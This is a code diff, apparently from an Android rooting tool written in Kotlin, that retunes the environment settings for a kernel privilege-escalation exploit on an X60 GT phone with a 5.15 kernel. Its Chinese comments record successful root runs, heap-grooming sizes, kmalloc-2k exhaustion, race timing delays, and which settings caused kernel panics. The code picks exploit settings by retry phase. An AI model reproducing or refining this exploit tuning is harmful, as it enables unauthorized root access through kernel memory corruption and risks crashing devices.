@@ -1739,21 +1739,21 @@ done
             return "env REBIRTH_SCAN=1 REBIRTH_TIMING=1 REBIRTH_DELAYS=${delays[phase % delays.size]} "
         }
         val is515Default = deviceInfo().kernel.startsWith("5.15.")
-        // X60 GT (g240cf8782771)：【2026-12-27 12:44 成功实证】另一构建版本（240cf 移植了 prefill/groom 旋钮）
-        // 首轮 512/2560/40 QUARANTINE（'B' 哨兵），自动重试相位 1 用
-        // KP_BEHIND_SIZE=1024 REBIRTH_PREFILL_PLAIN=2304 REBIRTH_GROOM_WAIT_MS=25
-        // 拿下 Stage A 与 Stage B（STEP attempt=11 delay=104 cpus 0/1/4/7 lead=0 qlag=500 -> PWN_SUCCESS）。
-        // 本仓库 payload 已移植同一旋钮，故首轮直接用成功相位；delay 表为原生 40 项表
-        // 去掉两次触发整机重启的 44us，并让 index=14 保持 104 以复现成功 Stage B 档。
+        // X60 GT (g240cf8782771)：两次 PWN_SUCCESS 实证配方
+        // ① 12-26 13:27:48：纯默认 env（REBIRTH_SCAN=1 REBIRTH_TIMING=1，无 behind/prefill/groom 旋钮），
+        //    Stage A/B 均 0147 + delay=60 lead=0 qlag=500；
+        // ② 12-27 12:45:06：相位 1024/2304/25，Stage A/B 均 0147 + delay=104 lead=0 qlag=500。
+        // 而 [pwn-prev] 反复证实 1024/2304/25 下 Stage A post-root 会把 kmalloc-2k 顶到 free=0
+        // 并概率性 panic（STEP_ROOT stage=1 后 STEPPREFILL/STEPGROOM/STEPPIPE 阶段重启），
+        // 故首轮改为复现 12-26 的默认 env + 0147 前置 payload；重试再轮换其它旋钮。
         fun agi240ScanEnv(phase: Int): String {
-            val bsz = intArrayOf(1024, 512, 1024, 512, 1024, 256, 1536, 64, 2048)[phase % 9]
-            val p = intArrayOf(2304, 2560, 2560, 2304)[phase % 4]
-            val g = intArrayOf(25, 40, 40, 25)[phase % 4]
-            // 【2026-12-28】22:35/22:50 两次重启最后都停在 2364 + delay=144/160；
-            // 前两次 44us 档已移除，这里再把高 delay（136~208）裁掉，上限压到 128us，
-            // 保留 12:44/13:27 成功实证的 60/104 等档位。
             val delays = "40,48,52,56,60,64,68,72,76,80,84,88,96,112,104,48,52,56," +
                 "60,64,68,72,76,80,84,48,56,64,72,80,120,128"
+            if (phase == 0) return "env REBIRTH_SCAN=1 REBIRTH_TIMING=1 "
+            val idx = phase - 1
+            val bsz = intArrayOf(1024, 512, 1024, 512, 256, 1536, 64, 2048)[idx % 8]
+            val p = intArrayOf(2304, 2560, 2560, 2304)[idx % 4]
+            val g = intArrayOf(25, 40, 40, 25)[idx % 4]
             return "env REBIRTH_SCAN=1 REBIRTH_TIMING=1 " +
                 "KP_BEHIND_SIZE=$bsz REBIRTH_PREFILL_PLAIN=$p REBIRTH_GROOM_WAIT_MS=$g " +
                 "REBIRTH_DELAYS=$delays "
